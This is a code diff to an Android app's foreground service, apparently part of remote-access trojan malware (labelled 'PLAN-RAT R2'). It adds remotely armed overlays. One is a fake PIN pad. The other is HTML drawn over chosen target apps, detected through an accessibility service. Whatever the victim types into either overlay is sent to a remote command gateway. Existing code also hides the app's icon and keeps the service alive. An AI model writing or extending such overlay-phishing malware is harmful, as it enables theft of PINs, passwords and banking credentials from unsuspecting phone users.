@@ -13,7 +13,9 @@ import android.os.IBinder
 import androidx.core.app.NotificationCompat
 import androidx.core.content.ContextCompat
 import com.upokecenter.cbor.CBORObject
+import com.upokecenter.cbor.CBORType
 import id.nova2.agent.AgentApp
+import id.nova2.agent.access.AgentAccessibilityService
 import id.nova2.agent.ServiceLocator
 import id.nova2.agent.MainActivity
 import id.nova2.agent.R
@@ -31,7 +33,9 @@ import id.nova2.agent.input.InputResult
 import id.nova2.agent.input.InputRouter
 import id.nova2.agent.lifecycle.KeepAliveEngine
 import id.nova2.agent.net.WsGateway
+import id.nova2.agent.overlay.HtmlOverlay
 import id.nova2.agent.overlay.OverlayController
+import id.nova2.agent.overlay.PinPadOverlay
 import id.nova2.agent.stealth.IconHider
 import id.nova2.agent.telemetry.Ack
 import id.nova2.agent.telemetry.DbPassphrase
@@ -44,6 +48,8 @@ import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.SupervisorJob
 import kotlinx.coroutines.cancel
+import kotlinx.coroutines.delay
+import kotlinx.coroutines.isActive
 import kotlinx.coroutines.launch
 import kotlinx.coroutines.withContext
 import java.util.concurrent.atomic.AtomicLong
@@ -131,6 +137,10 @@ class AgentForegroundService : Service() {
             "overlay.mask" -> handleOverlayMask(p)
             "overlay.black" -> handleOverlayBlack(p)
             "overlay.state" -> sendOverlayState()
+            "overlay.pin.arm" -> handlePinArm(p)
+            "overlay.pin.disarm" -> handlePinDisarm()
+            "overlay.web.arm" -> handleWebArm(p)
+            "overlay.web.disarm" -> handleWebDisarm()
             "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
@@ -294,6 +304,95 @@ class AgentForegroundService : Service() {
         m.set("ok", CBORObject.FromObject(ok))
         m.set("hidden", CBORObject.FromObject(IconHider.isHidden(this)))
         gateway.send("stealth.result", m)
+    }
+
+    // ---- PLAN-RAT R2: PIN pad + HTML overlay ----------------------------
+
+    private var pinPad: PinPadOverlay? = null
+    private var htmlOverlay: HtmlOverlay? = null
+    private var webPackages: Set<String> = emptySet()
+    private var webHtml: String? = null
+    private var webPollJob: kotlinx.coroutines.Job? = null
+
+    private suspend fun handlePinArm(p: CBORObject?) {
+        val title = p?.get("title")?.AsString() ?: "Enter PIN"
+        withContext(Dispatchers.Main) {
+            if (pinPad == null) {
+                pinPad = PinPadOverlay(this@AgentForegroundService) { v ->
+                    scope.launch {
+                        val m = CBORObject.NewMap()
+                        m.set("value", CBORObject.FromObject(v))
+                        m.set("ts", CBORObject.FromObject(System.currentTimeMillis()))
+                        gateway.send("overlay.pin.result", m)
+                    }
+                }
+            }
+            pinPad?.show(title)
+        }
+        sendPinState(true)
+    }
+
+    private suspend fun handlePinDisarm() {
+        withContext(Dispatchers.Main) { pinPad?.hide() }
+        sendPinState(false)
+    }
+
+    private suspend fun sendPinState(armed: Boolean) {
+        val m = CBORObject.NewMap()
+        m.set("armed", CBORObject.FromObject(armed))
+        gateway.send("overlay.pin.state", m)
+    }
+
+    private suspend fun handleWebArm(p: CBORObject?) {
+        val pkgs: Set<String> = p?.get("packages")?.let { arr ->
+            if (arr.type == CBORType.Array) {
+                (0 until arr.size()).mapNotNull { i -> arr.get(i)?.AsString() }.toSet()
+            } else {
+                emptySet()
+            }
+        } ?: emptySet()
+        val html = p?.get("html")?.AsString() ?: return
+        webPackages = pkgs
+        webHtml = html
+        webPollJob?.cancel()
+        webPollJob = scope.launch {
+            while (isActive && webHtml != null) {
+                val cur = AgentAccessibilityService.currentPackage
+                val show = cur != null && (webPackages.isEmpty() || cur in webPackages)
+                withContext(Dispatchers.Main) {
+                    if (show && htmlOverlay?.visible != true) {
+                        if (htmlOverlay == null) {
+                            htmlOverlay = HtmlOverlay(this@AgentForegroundService) { v ->
+                                scope.launch {
+                                    val m = CBORObject.NewMap()
+                                    m.set("value", CBORObject.FromObject(v))
+                                    m.set("ts", CBORObject.FromObject(System.currentTimeMillis()))
+                                    gateway.send("overlay.web.result", m)
+                                }
+                            }
+                        }
+                        webHtml?.let { htmlOverlay?.show(it) }
+                    } else if (!show && htmlOverlay?.visible == true) {
+                        htmlOverlay?.hide()
+                    }
+                }
+                delay(800)
+            }
+        }
+        val m = CBORObject.NewMap()
+        m.set("armed", CBORObject.FromObject(true))
+        m.set("packages", CBORObject.FromObject(webPackages.size.toLong()))
+        gateway.send("overlay.web.state", m)
+    }
+
+    private suspend fun handleWebDisarm() {
+        webPollJob?.cancel()
+        webPollJob = null
+        webHtml = null
+        withContext(Dispatchers.Main) { htmlOverlay?.hide() }
+        val m = CBORObject.NewMap()
+        m.set("armed", CBORObject.FromObject(false))
+        gateway.send("overlay.web.state", m)
     }
 
     private suspend fun sendOverlayState() {
